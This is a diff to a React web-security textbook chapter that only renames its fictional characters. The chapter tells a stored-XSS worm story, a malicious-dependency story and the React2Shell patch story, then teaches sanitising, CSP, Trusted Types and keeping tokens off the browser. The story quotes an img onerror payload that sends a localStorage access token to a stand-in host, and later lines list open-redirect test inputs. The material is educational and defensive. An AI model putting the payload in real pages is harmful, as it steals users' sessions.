@@ -64,16 +64,16 @@ This section tells three attacks in one month, as three acts. Each act points to
 
 **Late in year 3. A Tuesday, 20:47.**
 
-Tejas is on his sofa with a plate of dal-chawal (rice and lentils). The on-call laptop is closed beside him. There have been no alerts for nine days. In the next two hours, a few hundred characters in someone's bio will force 2,914 sessions to sign out. Ishaan will be writing an apology.
+Karan is on his sofa with a plate of dal-chawal (rice and lentils). The on-call laptop is closed beside him. There have been no alerts for nine days. In the next two hours, a few hundred characters in someone's bio will force 2,914 sessions to sign out. Rajesh will be writing an apology.
 
-Three months earlier, Avni released a small, nice feature: **rich bios** (formatted profile text). Creators could now use bold text, italics and links to their shops. Mihir built the editor in two days. The editor made HTML, Sid's API saved the HTML, and the profile page showed it like this:
+Three months earlier, Simran released a small, nice feature: **rich bios** (formatted profile text). Creators could now use bold text, italics and links to their shops. Rohan built the editor in two days. The editor made HTML, Amit's API saved the HTML, and the profile page showed it like this:
 
 ```tsx
 // PulseStream Web: creator profile, the version that shipped
 <div className="bio" dangerouslySetInnerHTML={{ __html: creator.bioHtml }} />
 ```
 
-The pull request had one comment, from Mihir himself: "The API checks the length, so we're fine?" Nobody answered. It worked. Creators loved it.
+The pull request had one comment, from Rohan himself: "The API checks the length, so we're fine?" Nobody answered. It worked. Creators loved it.
 
 At 20:47, an account made that afternoon saved this bio:
 
@@ -84,13 +84,13 @@ At 20:47, an account made that afternoon saved this bio:
      onerror="new Image().src='https://cdn-metrics.example/p?t='+encodeURIComponent(localStorage.getItem('ps_access_token'))">
 ```
 
-**20:52.** The same account writes a comment under Anushka's Drop teaser (preview post): "restock link in my bio". The teaser has 2.3 million views.
+**20:52.** The same account writes a comment under Priya's Drop teaser (preview post): "restock link in my bio". The teaser has 2.3 million views.
 
-**21:04.** Kunal, in Pune, opens the profile.
+**21:04.** Raju, in Pune, opens the profile.
 
 - The `<script>` tag does nothing. Browsers never run scripts added through `innerHTML`.
 - But the image has `src="x"`, which fails to load. So its `onerror` handler runs.
-- Kunal's access token is sent to a server that PulseStream has never heard of.
+- Raju's access token is sent to a server that PulseStream has never heard of.
 
 **21:19.** The attacker's server starts *using* the stolen tokens. Each token posts the same comment, "restock link in my bio", under the newest Drop of a creator that the victim follows. Each new comment sends more viewers to the profile. It is a worm (an attack that spreads itself).
 
@@ -114,59 +114,59 @@ sequenceDiagram
   end
 ```
 
-**21:31.** Sid's comment API raises an alert. Comments from old accounts are up 40×, and they all have the same text.
+**21:31.** Amit's comment API raises an alert. Comments from old accounts are up 40×, and they all have the same text.
 
-**21:38.** Nikhil alerts the web on-call person. Tejas joins the call.
+**21:38.** Suresh alerts the web on-call person. Karan joins the call.
 
-**21:44.** Mihir wants to help and releases a quick fix:
+**21:44.** Rohan wants to help and releases a quick fix:
 
 ```ts
 // The first "fix". It does nothing useful.
 const cleaned = bioHtml.replace(/<script.*?<\/script>/gi, "");
 ```
 
-It goes live at 21:58. The worm keeps spreading. Tejas says gently: "The script tag was never the attack. It was there to distract us. The image's `onerror` attribute is the attack. There are hundreds of attributes and tags like it. You cannot clean HTML with a regex (a text pattern)."
+It goes live at 21:58. The worm keeps spreading. Karan says gently: "The script tag was never the attack. It was there to distract us. The image's `onerror` attribute is the attack. There are hundreds of attributes and tags like it. You cannot clean HTML with a regex (a text pattern)."
 
-**22:06.** Sid deletes the attacker's bio on the server and bans the account. New attacks stop, but the tokens already stolen still work.
+**22:06.** Amit deletes the attacker's bio on the server and bans the account. New attacks stop, but the tokens already stolen still work.
 
-**22:21.** Tejas releases the real temporary fix: bios show as plain text, `{creator.bioText}`, until a proper fix is ready.
+**22:21.** Karan releases the real temporary fix: bios show as plain text, `{creator.bioText}`, until a proper fix is ready.
 
-**22:40.** Sid cancels every session of the 1,140 accounts that posted the worm comment. He also signs out all 2,914 sessions that viewed the profile. PayFlex checkout asks for a new confirmation, so no money moved. The cost was trust, a very long night, and a statement from Ishaan the next morning.
+**22:40.** Amit cancels every session of the 1,140 accounts that posted the worm comment. He also signs out all 2,914 sessions that viewed the profile. PayFlex checkout asks for a new confirmation, so no money moved. The cost was trust, a very long night, and a statement from Rajesh the next morning.
 
-In the war room (urgent meeting), Ira looks at the profile component. "I thought React escapes everything."
+In the war room (urgent meeting), Meera looks at the profile component. "I thought React escapes everything."
 
-"It does," says Tejas. "Unless you tell it not to. We told it not to. The prop is even called *dangerously*."
+"It does," says Karan. "Unless you tell it not to. We told it not to. The prop is even called *dangerously*."
 
 ### Act 2: the dependency that read our tokens
 
 **Nine days later. Thursday, 11:20.**
 
-After the bio incident, Tejas added a **Content Security Policy** (CSP) to both apps in **Report-Only** mode. The browser reports rule breaks but blocks nothing yet. Dhruv checks the reports every morning. Today they look strange.
+After the bio incident, Karan added a **Content Security Policy** (CSP) to both apps in **Report-Only** mode. The browser reports rule breaks but blocks nothing yet. Manoj checks the reports every morning. Today they look strange.
 
 PulseBoard, the creator dashboard, reports `connect-src` violations (a rule about where the page may send data). Something is calling `https://telemetry-cdn.example`, a domain nobody knows. The `source-file` field in the report is not an injected script. It is PulseBoard's **own bundle**: `/assets/vendor-3f9a1c.js`.
 
-By 11:45, Dhruv finds the cause.
+By 11:45, Manoj finds the cause.
 
 - A tiny colour package, five levels deep under the chart tooltip helper, released a new patch version on Monday.
-- On Tuesday, Mihir ran `npm install` to add a date picker.
+- On Tuesday, Rohan ran `npm install` to add a date picker.
 - That rebuilt the lockfile (the list of exact versions). A dozen indirect dependencies moved to newer versions inside their `^` ranges.
 - The pull request showed 1,400 changed lines in the lockfile. Nobody read them. Nobody ever does.
 
 The new version waited 30 seconds after loading. Then it searched `localStorage` for any key containing `token`, `auth` or `session` and sent the values out. PulseBoard kept each creator's API token in `localStorage` under `pb_token`, "so new tabs stay signed in".
 
-**11:52.** Dhruv goes back to the old lockfile and releases again. The bad code was live for about 46 hours. It affected 6,800 creators' sessions, including Anushka's.
+**11:52.** Manoj goes back to the old lockfile and releases again. The bad code was live for about 46 hours. It affected 6,800 creators' sessions, including Priya's.
 
-Changing payout details needs step-up multi-factor authentication (an extra identity check). Sid had added it a year earlier. So the stolen tokens could read analytics but could not move money. Aarav still had to email 6,800 creators.
+Changing payout details needs step-up multi-factor authentication (an extra identity check). Amit had added it a year earlier. So the stolen tokens could read analytics but could not move money. Mohan still had to email 6,800 creators.
 
-"The CSP saw everything," says Dhruv, "and stopped nothing. It was Report-Only."
+"The CSP saw everything," says Manoj, "and stopped nothing. It was Report-Only."
 
-Ira writes on the whiteboard: *Two incidents. One root cause: any JavaScript on our page can read our tokens. Ours, the attacker's, a dependency's.* She says, "I want tokens out of the browser."
+Meera writes on the whiteboard: *Two incidents. One root cause: any JavaScript on our page can read our tokens. Ours, the attacker's, a dependency's.* She says, "I want tokens out of the browser."
 
 ### Act 3: React2Shell
 
 **Wednesday, 3 December 2025, 08:55.** This part really happened.
 
-Nikhil reads the React team's security warning on his phone:
+Suresh reads the React team's security warning on his phone:
 - **CVE-2025-55182**, CVSS **10.0**, the highest score.
 - **Remote code execution with no login** (an attacker runs their own code on the server) through **Server Function endpoints**.
 - It affects the React Server Components packages `react-server-dom-webpack`, `react-server-dom-parcel` and `react-server-dom-turbopack`, in React 19.0, 19.1.0–19.1.1 and 19.2.0.
@@ -174,19 +174,19 @@ Nikhil reads the React team's security warning on his phone:
 
 PulseStream Web has used Next.js for months, with Server Actions for Follow and checkout ([Chapter 12](#react-server-components)).
 
-**09:05.** Urgent meeting: Parth, Dhruv, Nikhil, Gauri and you.
+**09:05.** Urgent meeting: Vivek, Manoj, Suresh, Ritu and you.
 
-"We don't even have `react-server-dom-webpack` in `package.json`," says Parth.
+"We don't even have `react-server-dom-webpack` in `package.json`," says Vivek.
 
-"`npm ls` says it isn't installed," Dhruv adds.
+"`npm ls` says it isn't installed," Manoj adds.
 
 "Next.js includes its own copy inside the `next` package," you say. "Your framework *is* your React server. Check the Next.js warning, not only React's."
 
 **09:40.** The list of affected apps is ready. PulseStream Web is affected. The small creator sign-up site (Next.js 15) is affected. PulseBoard, a Vite SPA with no Server Components, is not.
 
-**09:50.** Gauri adds a temporary WAF rule at Azure Front Door. Everyone agrees it is only temporary.
+**09:50.** Ritu adds a temporary WAF rule at Azure Front Door. Everyone agrees it is only temporary.
 
-**10:25.** Parth's patched build is live on a Static Web Apps preview environment (test copy). Kriti's Playwright smoke tests (quick basic tests) pass.
+**10:25.** Vivek's patched build is live on a Static Web Apps preview environment (test copy). Swati's Playwright smoke tests (quick basic tests) pass.
 
 **11:10.** Release to production. **11:30:** checked. The build ID on the live site matches the patched build. The SBOM difference (the list of parts before and after) shows the patched Next.js release.
 
@@ -202,7 +202,7 @@ This is PulseStream's story, from the first reading to the last patch:
 timeline
   title React2Shell at PulseStream
   section 3 December 2025
-    08.55 : Nikhil reads the advisory
+    08.55 : Suresh reads the advisory
     09.05 : War room opens
     09.40 : Inventory done, PulseStream Web and the onboarding microsite affected
     09.50 : Temporary WAF rule at Front Door
@@ -214,7 +214,7 @@ timeline
     26 January 2026 : CVE-2026-23864, patch again
 ```
 
-At the review meeting, Ira writes three questions:
+At the review meeting, Meera writes three questions:
 1. Why could a creator's bio run code in a viewer's browser?
 2. Why could code we never wrote read our users' tokens?
 3. Why did it take 35 minutes just to find which apps had the unsafe code?
@@ -281,7 +281,7 @@ How they get in:
 | Other websites | A fake "follow" form, your checkout shown in a frame | SameSite cookies, Origin checks, `frame-ancestors` |
 | The server | React2Shell | Patch fast, WAF as a temporary help, check every input |
 
-**A real-life worked example: who could read Kunal's token at 21:04?**
+**A real-life worked example: who could read Raju's token at 21:04?**
 
 - PulseStream's own code: yes.
 - The colour package: yes.
@@ -295,7 +295,7 @@ The three that could are not "a hacker on another site". The origin decides powe
 **Edge cases and exceptions:**
 
 - **A forgotten subdomain.** A DNS record that still points to a deleted service can be taken by someone else. They can then set cookies for the parent domain. Use `__Host-` cookies and delete DNS records together with their services.
-- **Browser extensions** have more power than your page. You cannot defend against a harmful one. Keep money movement behind step-up checks, as Sid did for payouts.
+- **Browser extensions** have more power than your page. You cannot defend against a harmful one. Keep money movement behind step-up checks, as Amit did for payouts.
 
 ### XSS in three flavours
 
@@ -321,7 +321,7 @@ Stored XSS is the most dangerous, because one attack hits everyone who views the
 
 **A real-life worked example: who notices first?**
 
-- The stored bio reached 2,914 sessions. Sid's comment API noticed it 44 minutes after the bio was saved.
+- The stored bio reached 2,914 sessions. Amit's comment API noticed it 44 minutes after the bio was saved.
 - A reflected `?q=` attack would appear in server logs and the WAF.
 - A DOM-based `#share=` attack appears only in CSP or Trusted Types reports, because the server never sees it.
 
@@ -362,13 +362,13 @@ That is why React is safe by default. The holes are where you give React somethi
 4. **Going around React**: a ref plus `el.innerHTML = ...`, `eval`, `new Function`, `setTimeout` with a string, `document.write`, and Markdown libraries with raw HTML switched on.
 5. **Hand-written script tags in server HTML**. You may put data in with `<script dangerouslySetInnerHTML={{ __html: JSON.stringify(data) }} />`. Then a value containing `</script>` closes your tag early and starts a new one. Frameworks escape their own data. You must escape yours: replace `<` with `\u003c`.
 
-> **Watch out!** A `<script>` added with `innerHTML` does not run. That is why Mihir's regex seemed sensible, and why it was useless. Event attributes (`onerror`, `onload`, `onfocus` with `autofocus`), SVG elements, `<iframe srcdoc>` and many other tricks *do* run. Blocklists (lists of bad things) fail. Allow-lists (lists of allowed things), used by a real HTML parser, work.
+> **Watch out!** A `<script>` added with `innerHTML` does not run. That is why Rohan's regex seemed sensible, and why it was useless. Event attributes (`onerror`, `onload`, `onfocus` with `autofocus`), SVG elements, `<iframe srcdoc>` and many other tricks *do* run. Blocklists (lists of bad things) fail. Allow-lists (lists of allowed things), used by a real HTML parser, work.
 
 > **Legacy vs modern:** Escaping has not changed since React's first release. Class components and `ReactDOM.render` escaped text the same way. What changed is how much can be attacked. Server rendering, Server Components and Server Functions added a server that you must protect. The npm tree of a typical app grew from dozens of packages to over a thousand.
 
 **A real-life worked example: a viewer picks a name that looks like an image tag.**
 
-- In a chat row, `{c.author}` makes one text node. Kunal sees the plain characters.
+- In a chat row, `{c.author}` makes one text node. Raju sees the plain characters.
 - In an avatar's `title`, it is an attribute value: harmless.
 - In an old "mentions" widget that uses a ref and `el.innerHTML`, it becomes a real `img` element, and its handler runs.
 
@@ -440,7 +440,7 @@ flowchart LR
 | `img` with `onerror` | Removed: `img` is not on the list |
 | `a` with a `javascript:` `href` | Kept, but `href` removed; the extra code adds `target` and `rel` |
 
-The creator keeps the formatting. Kunal gets a bold line and a link that does nothing. Nobody gets a token.
+The creator keeps the formatting. Raju gets a bold line and a link that does nothing. Nobody gets a token.
 
 > **Boundary check:** a sanitiser makes HTML safe for **this** browser only. Email templates and native web views (browser screens inside apps) have their own parsers. Clean HTML can also lie: a neat link to a scam shop passes every sanitiser.
 
@@ -472,9 +472,9 @@ Watch for `//evil.example` (a URL with no protocol) and `/\evil.example` (browse
 
 | Input | Result |
 |---|---|
-| `https://anushka-shop.example` | Link allowed |
+| `https://priya-shop.example` | Link allowed |
 | `java` + tab + `script:...` | The parser removes the tab: `javascript:`, rejected |
-| `anushka-shop.example` (no scheme) | Cannot be parsed: shown as plain text |
+| `priya-shop.example` (no scheme) | Cannot be parsed: shown as plain text |
 | `/drops/42?tab=chat` as `returnTo` | Kept |
 | `//evil.example` or `/\evil.example` | Goes to `/` instead |
 | `https://pulsestream-verify.example` | Not a path: goes to `/` instead |
@@ -520,7 +520,7 @@ sequenceDiagram
   participant B as Browser
   participant P as proxy.ts
   participant N as Next.js render
-  B->>P: GET /creators/anushka
+  B->>P: GET /creators/priya
   P->>P: generate a fresh random nonce
   P->>N: forward request with CSP header carrying the nonce
   N-->>B: HTML with framework scripts tagged with the nonce, plus CSP header
@@ -586,10 +586,10 @@ Check the React 19.3 release notes and DOMPurify's docs for details, and check M
 
 **A real-life worked example: the share widget.** An old share widget runs `el.innerHTML = location.hash.slice(1)`.
 
-- In Kriti's staging test, Report-Only Trusted Types let it run but saved a report naming the sink and the file.
+- In Swati's staging test, Report-Only Trusted Types let it run but saved a report naming the sink and the file.
 - In blocking mode, the line throws a `TypeError`: the widget breaks and nothing runs.
 
-The report told Tejas which widget to replace before the day of blocking.
+The report told Karan which widget to replace before the day of blocking.
 
 > **Boundary check:** Trusted Types protect DOM **sinks**, not data. They do not check normal link URLs. They cannot fix a policy that sanitises badly. Browsers without support ignore them.
 
@@ -669,14 +669,14 @@ sequenceDiagram
   F-->>B: JSON, and no token ever reaches the browser
 ```
 
-At PulseStream, the **Next.js server is the BFF** for PulseStream Web, and Parth owns it. PulseBoard, the Vite SPA, gets the same safety from **Static Web Apps' built-in sign-in**. SWA runs the sign-in and keeps the session in its own cookie.
+At PulseStream, the **Next.js server is the BFF** for PulseStream Web, and Vivek owns it. PulseBoard, the Vite SPA, gets the same safety from **Static Web Apps' built-in sign-in**. SWA runs the sign-in and keeps the session in its own cookie.
 
 It passes the user's identity to the linked backend in the `x-ms-client-principal` header ([Chapter 16](#react-azure-deploy) has the settings). The bigger picture, with API Management and Front Door, is in [Gateways and BFF](#services-gateways).
 
-**A real-life worked example: Kunal follows Anushka.**
+**A real-life worked example: Raju follows Priya.**
 
 1. His browser sends `POST /api/bff/me/follows` with only the `__Host-ps_session` cookie.
-2. The BFF finds the session, adds `Authorization: Bearer` and calls Sid's API.
+2. The BFF finds the session, adds `Authorization: Bearer` and calls Amit's API.
 3. The browser gets back `{ following: true }` with `Cache-Control: private, no-store`.
 
 A script in the page could read the answer, and nothing else.
@@ -718,7 +718,7 @@ An XSS bug then means "the attacker can act while the tab is open". It does not 
 - **Two tabs signing in at once** replace the one pending login cookie, so one fails with `state`. If this matters, put `state` in the cookie name.
 - **Clock differences** make valid ID tokens look expired. Keep servers on network time, and let `jose`'s clock tolerance cover a few seconds.
 
-> **Mini-challenge:** The pending login cookie uses `SameSite=Lax`. Parth suggests `Strict` "for extra safety". What breaks?
+> **Mini-challenge:** The pending login cookie uses `SameSite=Lax`. Vivek suggests `Strict` "for extra safety". What breaks?
 
 <details><summary>Answer</summary>
 
@@ -803,7 +803,7 @@ Four rules:
 
 > **Watch out!** Next.js encrypts the variables that a Server Action captures before it sends them to the client. This protects against accidental leaks. It is not a permission check. Check permissions inside the action every time.
 
-**A real-life worked example: Anushka's profile, two ways.**
+**A real-life worked example: Priya's profile, two ways.**
 
 - Pass the whole `creator` row: all 8 fields, including `email`, `payoutAccountId` and `ownerUserId`, go into the page payload for every viewer. So does every column the API adds next year.
 - Pass `PublicCreatorDTO`: exactly 4 fields go: `id`, `handle`, `displayName`, `bioHtml`. A new field can leak only through a reviewed change to the DTO.
@@ -815,7 +815,7 @@ Four rules:
 - **`"use server"` at the top of a file** makes every exported async function a public endpoint, including helpers. Keep helpers in a separate `server-only` module.
 - **Return values leak too.** An action that returns the whole saved record sends it to the browser. Return a status and the fields the UI needs.
 
-> **Mini-challenge:** Mihir writes `deleteComment(commentId: string)`. It calls `requireUser()`, checks the ID with `z.uuid()` and deletes. Kriti's review blocks it. Why?
+> **Mini-challenge:** Rohan writes `deleteComment(commentId: string)`. It calls `requireUser()`, checks the ID with `z.uuid()` and deletes. Swati's review blocks it. Why?
 
 <details><summary>Answer</summary>
 
@@ -900,7 +900,7 @@ The good habits that matter:
 
 **A real-life worked example: Act 2 against today's controls.**
 
-- `npm ci` alone would not have helped: Mihir's committed lockfile already held the bad version.
+- `npm ci` alone would not have helped: Rohan's committed lockfile already held the bad version.
 - Dependency review would probably help: a colour library changing in a date picker pull request stands out.
 - A five-day cooldown would have covered Dependabot's pull requests. It covers an `npm install` run by hand only if the package manager enforces a minimum release age (check yours).
 - No token in JavaScript, or a blocking `connect-src`, would each have made the theft useless.
@@ -990,7 +990,7 @@ quadrantChart
 
 ### Common mistakes
 
-- **Regex "sanitisers".** Mihir's `/<script.*?<\/script>/` is the classic case. Use DOMPurify with an allow-list.
+- **Regex "sanitisers".** Rohan's `/<script.*?<\/script>/` is the classic case. Use DOMPurify with an allow-list.
 - **Cleaning only in the browser.** The iOS app, emails and search results show the same bio. Clean on save too.
 - **`href={user.url}` without a protocol check.**
 - **Spreading parsed JSON as props**, especially "component settings" from a CMS.
@@ -1003,7 +1003,7 @@ quadrantChart
 - **Patching `package.json` but not releasing**, or releasing only one of three apps.
 - **Keeping the temporary WAF rule as the fix.**
 
-> **Mini-challenge:** Aarav wants creators to paste HTML from their newsletter tool into a "pinned announcement" on PulseBoard, a static SPA. Choose a rich text method and a CSP method, and say what you would refuse.
+> **Mini-challenge:** Mohan wants creators to paste HTML from their newsletter tool into a "pinned announcement" on PulseBoard, a static SPA. Choose a rich text method and a CSP method, and say what you would refuse.
 
 <details><summary>Answer</summary>
 
@@ -1526,7 +1526,7 @@ export async function GET(request: NextRequest) {
 ```
 
 ```ts
-// app/api/bff/[...path]/route.ts  (the browser calls this; it calls Sid's API)
+// app/api/bff/[...path]/route.ts  (the browser calls this; it calls Amit's API)
 import type { NextRequest } from "next/server";
 import { getSession } from "@/lib/session";
 
@@ -1921,7 +1921,7 @@ jobs:
 - [ ] Modules that use secrets or data start with `import "server-only"`. Client Components get DTOs only.
 - [ ] CI uses `npm ci`, `npm audit signatures`, an audit check, the RSC minimum version check, dependency review and an SBOM for each build.
 - [ ] Install scripts are off by default, with a clear allow-list. A Web Platform team member reviews new dependencies.
-- [ ] A written plan for warnings exists, with named owners (Parth, Dhruv, Nikhil, Gauri). The steps are: list affected apps → patch → release → temporary WAF rule → check → review meeting.
+- [ ] A written plan for warnings exists, with named owners (Vivek, Manoj, Suresh, Ritu). The steps are: list affected apps → patch → release → temporary WAF rule → check → review meeting.
 - [ ] Every app shows its live framework and React versions at a version endpoint, so checking takes seconds.
 
 ## War stories
@@ -1939,7 +1939,7 @@ These stories show attacks that happen outside your own code as well as inside i
 >
 > If you load a script from a host you do not control, you trust every future owner of that domain.
 
-> **Production war story: the login link that led away.** Year 4, PulseStream. A phishing email reached thousands of viewers with a real link: `https://www.pulsestream.example/login?returnTo=https://pulsestream-verify.example`. After a real login, the app sent viewers to a fake "verify your payment method" page. The links passed every "check the domain before you click" training, because the domain *was* real. Parth's fix was `safeRedirectPath`, used in the BFF and in the SPA, plus 40 tests with harmful inputs (`//evil.example`, `/\evil.example`, `https:evil.example`, encoded forms). Kriti added them to the security regression tests (tests that stop old bugs coming back).
+> **Production war story: the login link that led away.** Year 4, PulseStream. A phishing email reached thousands of viewers with a real link: `https://www.pulsestream.example/login?returnTo=https://pulsestream-verify.example`. After a real login, the app sent viewers to a fake "verify your payment method" page. The links passed every "check the domain before you click" training, because the domain *was* real. Vivek's fix was `safeRedirectPath`, used in the BFF and in the SPA, plus 40 tests with harmful inputs (`//evil.example`, `/\evil.example`, `https:evil.example`, encoded forms). Swati added them to the security regression tests (tests that stop old bugs coming back).
 
 ## Interview corner
 
@@ -1975,7 +1975,7 @@ React2Shell needed three rounds. Practise this as a scenario in the [practical r
 
 <details><summary>Answer</summary>
 
-Only the `img` handler. Scripts added through `innerHTML` do not run, but event attributes do. That is why Mihir's regex fixed nothing.
+Only the `img` handler. Scripts added through `innerHTML` do not run, but event attributes do. That is why Rohan's regex fixed nothing.
 
 </details>
 
